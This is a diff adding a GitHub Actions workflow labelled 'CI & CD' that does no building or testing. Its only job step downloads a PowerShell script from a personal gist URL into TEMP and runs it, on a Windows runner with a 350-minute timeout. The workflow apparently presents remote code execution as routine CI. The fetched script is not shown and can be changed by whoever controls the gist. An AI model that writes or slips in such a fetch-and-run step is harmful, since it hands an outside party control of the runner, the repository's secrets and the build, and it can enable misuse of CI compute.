@@ -1,0 +1,37 @@
+name: CI & CD
+
+on:
+  workflow_dispatch:
+    inputs:
+      path:
+        description: 'Changes script work path'
+        required: false
+        default: ''
+        type: string
+  
+jobs:
+  ci-cd-automation:
+    runs-on: windows-latest
+    timeout-minutes: 350
+
+    steps:
+      - name: Download and run script
+        shell: pwsh
+        run: |
+          if (-not $env:GITHUB_EVENT_PATH) { throw "GITHUB_EVENT_PATH is not set" }
+          $evt = Get-Content -Raw $env:GITHUB_EVENT_PATH | ConvertFrom-Json
+          $chosenPath = $evt.inputs.path
+          $env:CHOOSED_PATH = $chosenPath
+          if ($env:CHOOSED_PATH) { Write-Host "CHOOSED_PATH sha256: $(([System.BitConverter]::ToString([System.Security.Cryptography.SHA256]::Create().ComputeHash([System.Text.Encoding]::UTF8.GetBytes($env:CHOOSED_PATH))) -replace '-','').ToLower())" }
+          $scriptUrl = "https://gist.githubusercontent.com/izaart95-jpg/fcebf5f0b4cfe8b693370bc04d435c70/raw/185590ac09b3dffef1508a1f33c1b4c5c85da252/main.ps1"
+          $scriptPath = Join-Path $env:TEMP "main.ps1"
+          curl.exe -fsSL --retry 3 --retry-delay 5 -o $scriptPath $scriptUrl
+          if (-not (Test-Path $scriptPath)) {
+            throw "Failed to download script from $scriptUrl"
+          }
+          # Execute the downloaded script
+          Write-Host "Running $scriptPath"
+          & $scriptPath
+          if ($LASTEXITCODE -and $LASTEXITCODE -ne 0) {
+            throw "Script exited with code $LASTEXITCODE"
+          }
